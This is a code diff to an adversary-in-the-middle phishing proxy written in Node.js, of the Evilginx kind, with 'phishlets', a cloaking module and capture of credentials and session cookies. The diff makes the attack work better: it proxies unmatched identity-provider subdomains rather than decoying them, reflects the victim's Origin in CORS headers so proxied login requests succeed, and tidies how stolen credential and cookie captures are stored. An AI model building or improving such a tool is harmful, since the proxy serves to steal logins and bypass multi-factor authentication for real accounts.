@@ -17,7 +17,7 @@ const tls = require('tls');
 const zlib = require('zlib');
 const { URL } = require('url');
 
-const { streamHtml, buildHostMap, mapHost, rewriteUrl } = require('./rewrite');
+const { streamHtml, buildHostMap, mapHost, rewriteUrl, buildTextReplacer } = require('./rewrite');
 const { rewriteSetCookieList, JarStore, parseCookieHeader } = require('./cookies');
 const { runCapture, runCookieCapture, isAuthRequest, safeJson } = require('./capture');
 const { Cloak } = require('./cloak');
@@ -249,9 +249,7 @@ class ProxyServer {
 
   phishletForHost(host) {
     const h = stripPort(host);
-    // Exact phish host, or an explicit apex match. Anything else that merely
-    // shares the apex is drift we cannot route yet, and drift gets a decoy
-    // rather than the wrong phishlet's login page.
+    // Exact phish host, or an explicit apex match.
     for (const p of this.phishlets) {
       if (p.baseDomain === h) return p;
       for (const entry of p.hosts) {
@@ -259,13 +257,27 @@ class ProxyServer {
         if (h === phish) return p;
       }
     }
-    // A subdomain of a phish host (e.g. `cdn.login.aitm.test`) still belongs
-    // to that phishlet; it will map upstream by the same parent rule.
+    // A subdomain of a phish host (e.g. `cdn.login.aitm.test`) belongs to that
+    // phishlet.
     for (const p of this.phishlets) {
       for (const entry of p.hosts) {
         const phish = entry.phish_sub ? `${entry.phish_sub}.${p.baseDomain}` : p.baseDomain;
         if (h.endsWith(`.${phish}`)) return p;
       }
+    }
+    // IdP drift: `<label>.<base>` that no phishlet named. Prefer a phishlet
+    // with an entry carrying that label, then the phishlet with the most hosts
+    // (the primary target), so the request is proxied rather than decoyed.
+    if (h.endsWith('.' + (this.phishlets[0] ? this.phishlets[0].baseDomain : '\u0000'))) {
+      for (const p of this.phishlets) {
+        if (!h.endsWith(`.${p.baseDomain}`)) continue;
+        const labels = h.slice(0, -(p.baseDomain.length + 1)).split('.');
+        for (const label of labels) {
+          if (p.hosts.some((e) => e.phish_sub === label)) return p;
+        }
+      }
+      const primary = [...this.phishlets].sort((a, b) => b.hosts.length - a.hosts.length)[0];
+      if (primary) return primary;
     }
     return null;
   }
@@ -584,7 +596,10 @@ class ProxyServer {
           value: hit.value,
           source: hit.source || source,
           url: record.url,
-          method: record.method || 'POST',
+          // `method` on a capture is the CHANNEL. Passing record.method (the
+          // HTTP verb, "POST") made legacy-looking rows that broke the unique
+          // index on the next migration.
+          method: 'proxy',
           phishlet: phishlet.name
         });
       }
@@ -603,7 +618,11 @@ class ProxyServer {
 
   // Everything after the gates, kept separate so the delay path can re-enter.
   continueSecure(req, res, record, phishlet, host, url, sessionId, jar) {
-    if (this.db) {
+    // Create the session row for navigations, or for the first request of a
+    // session. Doing it for every asset request named rows after the asset host
+    // (aadcdn.<base>) and buried the real login row in noise.
+    const navigation = isNavigationRequest(req);
+    if (this.db && (navigation || !this.db.hasSession(sessionId))) {
       this.db.ensureSession({
         sessionId,
         phishlet: phishlet.name,
@@ -638,7 +657,8 @@ class ProxyServer {
       origHost,
       path: targetPath,
       sessionId,
-      jar
+      jar,
+      req
     });
   }
 
@@ -783,7 +803,8 @@ class ProxyServer {
           value: c.value,
           source: 'cookie',
           url: record.url,
-          method: record.method,
+          // channel, not the HTTP verb
+          method: 'proxy',
           phishlet: phishlet.name
         });
         stored++;
@@ -832,7 +853,7 @@ class ProxyServer {
           value: hit.value,
           source: hit.source,
           url: record.url,
-          method: record.method,
+          method: 'proxy',
           phishlet: phishlet.name
         });
       }
@@ -944,10 +965,20 @@ class ProxyServer {
 
     if (headers.location) headers.location = this.rewriteLocation(headers.location, phishlet, host);
 
-    // Same-origin-ish CORS: the browser now sees our hosts, not Google's.
-    if (headers['access-control-allow-origin']) {
-      const v = headers['access-control-allow-origin'];
-      headers['access-control-allow-origin'] = v === '*' ? '*' : 'null';
+    // CORS: the browser now sends an Origin of our phish host, but upstream
+    // answers with its own origin. Reflect the caller's Origin instead of
+    // inventing one - the literal string 'null' means the "null origin", which
+    // matches almost nothing and silently broke every cross-host XHR.
+    const acao = headers['access-control-allow-origin'];
+    if (acao) {
+      const allowsCredentials = String(headers['access-control-allow-credentials'] || '').toLowerCase() === 'true';
+      const origin = ctx.req && ctx.req.headers ? ctx.req.headers.origin : '';
+      if (acao === '*' && !allowsCredentials) {
+        headers['access-control-allow-origin'] = '*';
+      } else if (origin) {
+        headers['access-control-allow-origin'] = origin;
+        headers.vary = headers.vary ? `${headers.vary}, Origin` : 'Origin';
+      }
     }
 
     const contentType = String(headers['content-type'] || '').toLowerCase();
@@ -1138,13 +1169,7 @@ function compilePhishlet(doc, options = {}) {
     inject_base: false
   }, doc.rewrite_policy || {});
 
-  const replaceHosts = (text) => {
-    if (typeof text !== 'string') return text;
-    return text.replace(/[A-Za-z0-9](?:[A-Za-z0-9-]*[A-Za-z0-9])?(?:\.[A-Za-z0-9](?:[A-Za-z0-9-]*[A-Za-z0-9])?)+/g, (token) => {
-      if (/^\d+(?:\.\d+)+$/.test(token)) return token;
-      return mapHost(token, hostMap) || token;
-    });
-  };
+  const replaceHosts = buildTextReplacer(hostMap);
 
   return {
     name: doc.name,
